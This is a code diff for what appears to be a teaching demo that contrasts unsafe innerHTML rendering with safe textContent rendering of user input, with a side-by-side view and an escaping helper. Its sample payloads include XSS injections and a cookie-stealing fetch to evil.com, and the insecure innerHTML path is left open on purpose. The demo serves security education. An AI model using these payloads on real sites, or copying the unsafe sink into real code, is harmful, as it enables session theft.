@@ -266,75 +266,123 @@ function initRLSDemo() {
   securityWarning.style.display = 'none';
 }
 
-// XSS Demo (Enhanced from existing)
+// XSS Demo (Enhanced with side-by-side comparison)
 function initXSSDemo() {
   const input = document.getElementById('xssInput');
   const output = document.getElementById('xssOut');
+  const outputInsecure = document.getElementById('xssOutInsecure');
+  const outputSecure = document.getElementById('xssOutSecure');
+  const comparison = document.getElementById('xssComparison');
+  const singleOutput = document.getElementById('xssSingleOutput');
+  const codePreview = document.getElementById('xssCodePreview');
+  const escapedCode = document.getElementById('xssEscapedCode');
+  const btnCompare = document.getElementById('btnCompare');
   const btnInsecure = document.getElementById('btnInsecure');
   const btnSecure = document.getElementById('btnSecure');
   const btnClear = document.getElementById('btnClear');
-  
+
   if (!input || !output) return;
 
-  btnInsecure?.addEventListener('click', () => {
-    // Intentionally unsafe for demo
-    const userInput = input.value;
-    output.innerHTML = userInput;
-    output.className = 'xss-output insecure';
-    
-    // Simulate XSS execution for demo purposes
-    // Check if input contains XSS patterns and simulate their execution
+  function escapeHtml(text) {
+    const div = document.createElement('div');
+    div.textContent = text;
+    return div.innerHTML;
+  }
+
+  function showXSSWarning(container, userInput) {
     if (userInput.includes('<script>') || userInput.includes('onerror=') || userInput.includes('onload=') || userInput.includes('document.cookie') || userInput.includes('fetch(')) {
-      // Add visual indicator that XSS would have executed
       setTimeout(() => {
-        // Show XSS execution warning
         const xssWarning = document.createElement('div');
         xssWarning.className = 'xss-executed';
-        
-        // Check if it's a cookie theft attack for specific warning
-        let warningMessage = '🚨 XSS EXECUTED! In a real app, malicious code would run here! 🚨';
+        let warningMessage = '🚨 XSS EXECUTED!';
         if (userInput.includes('document.cookie') || userInput.includes('fetch(')) {
-          warningMessage = '🍪 COOKIE THEFT ATTACK! Session cookies would be stolen and sent to evil.com! 🚨';
+          warningMessage = '🍪 COOKIE THEFT!';
         }
-        
         xssWarning.innerHTML = warningMessage;
         xssWarning.style.cssText = `
-          background: red; 
-          color: white; 
-          padding: 10px; 
-          border: 2px solid darkred; 
-          border-radius: 5px; 
-          margin: 10px 0; 
+          background: #ef4444;
+          color: white;
+          padding: 8px;
+          border: 2px solid #dc2626;
+          border-radius: 5px;
+          margin: 10px 0;
           animation: pulse 1s infinite;
           font-weight: bold;
+          text-align: center;
         `;
-        output.appendChild(xssWarning);
-        
-        // Simulate page background flash
-        document.body.style.backgroundColor = '#ff000033';
-        setTimeout(() => {
-          document.body.style.backgroundColor = '';
-        }, 1000);
-        
-        // Show alert after visual effects
-        setTimeout(() => {
-          alert('🚨 XSS Attack Simulated! In a real application, malicious JavaScript would have executed.');
-        }, 500);
-        
+        container.appendChild(xssWarning);
       }, 100);
+    }
+  }
+
+  // Compare both side-by-side
+  btnCompare?.addEventListener('click', () => {
+    const userInput = input.value;
+    if (!userInput.trim()) return;
+
+    // Show comparison view, hide single output
+    if (comparison) comparison.style.display = 'grid';
+    if (singleOutput) singleOutput.style.display = 'none';
+    if (codePreview) codePreview.style.display = 'block';
+
+    // Insecure side - innerHTML
+    if (outputInsecure) {
+      outputInsecure.innerHTML = userInput;
+      showXSSWarning(outputInsecure, userInput);
+    }
+
+    // Secure side - textContent
+    if (outputSecure) {
+      outputSecure.textContent = userInput;
+    }
+
+    // Show escaped code preview
+    if (escapedCode) {
+      escapedCode.textContent = escapeHtml(userInput);
     }
   });
 
+  btnInsecure?.addEventListener('click', () => {
+    const userInput = input.value;
+    if (!userInput.trim()) return;
+
+    // Show single output, hide comparison
+    if (comparison) comparison.style.display = 'none';
+    if (singleOutput) singleOutput.style.display = 'block';
+    if (codePreview) codePreview.style.display = 'none';
+
+    output.innerHTML = userInput;
+    output.className = 'xss-output insecure';
+    showXSSWarning(output, userInput);
+  });
+
   btnSecure?.addEventListener('click', () => {
-    // Safe text content
-    output.textContent = input.value;
+    const userInput = input.value;
+    if (!userInput.trim()) return;
+
+    // Show single output, hide comparison
+    if (comparison) comparison.style.display = 'none';
+    if (singleOutput) singleOutput.style.display = 'block';
+    if (codePreview) codePreview.style.display = 'block';
+
+    output.textContent = userInput;
     output.className = 'xss-output secure';
+
+    // Show escaped code preview
+    if (escapedCode) {
+      escapedCode.textContent = escapeHtml(userInput);
+    }
   });
 
   btnClear?.addEventListener('click', () => {
     input.value = '';
     output.textContent = '';
     output.className = '';
+    if (outputInsecure) outputInsecure.innerHTML = '';
+    if (outputSecure) outputSecure.textContent = '';
+    if (comparison) comparison.style.display = 'none';
+    if (singleOutput) singleOutput.style.display = 'block';
+    if (codePreview) codePreview.style.display = 'none';
   });
 
   // Add sample XSS payloads
@@ -351,7 +399,7 @@ function initXSSDemo() {
       </div>
     </details>
   `;
-  
+
   // Add event listeners for sample buttons
   const sampleButtons = samplesDiv.querySelectorAll('button[data-payload]');
   sampleButtons.forEach(btn => {
@@ -359,13 +407,13 @@ function initXSSDemo() {
       const payload = btn.dataset.payload;
       switch(payload) {
         case 'image':
-          input.value = '<img src=x onerror="this.style.backgroundColor=\'red\'; this.style.width=\'200px\'; this.style.height=\'50px\'; this.innerHTML=\'🚨 XSS EXECUTED! 🚨\';">';
+          input.value = '<img src=x onerror="this.style.backgroundColor=\'red\'; this.style.width=\'200px\'; this.style.height=\'50px\';">';
           break;
         case 'script':
-          input.value = '<script>document.body.style.backgroundColor="red"; setTimeout(() => document.body.style.backgroundColor="", 2000);</script>';
+          input.value = '<script>alert("XSS")</script>';
           break;
         case 'svg':
-          input.value = '<svg onload="this.innerHTML=\'<text x=10 y=20 fill=red>🚨 XSS EXECUTED! 🚨</text>\'; this.style.backgroundColor=\'yellow\';" width="200" height="30">';
+          input.value = '<svg onload="this.innerHTML=\'<text x=10 y=20 fill=red>XSS!</text>\';" width="200" height="30">';
           break;
         case 'cookie':
           input.value = '<img src=x onerror="fetch(\'https://evil.com/steal?cookie=\' + document.cookie)">';
@@ -373,7 +421,7 @@ function initXSSDemo() {
       }
     });
   });
-  
+
   input.parentNode.appendChild(samplesDiv);
 }
 
@@ -871,12 +919,7 @@ function initMindsetDemo() {
   if (typeof window !== 'undefined') {
     window.showThinking = function(type) {
       const output = document.getElementById('thinkingOutput');
-      if (!output) {
-        console.log('thinkingOutput element not found');
-        return;
-      }
-      
-      console.log('showThinking called with type:', type);
+      if (!output) return;
       
       if (type === 'developer') {
         output.innerHTML = `
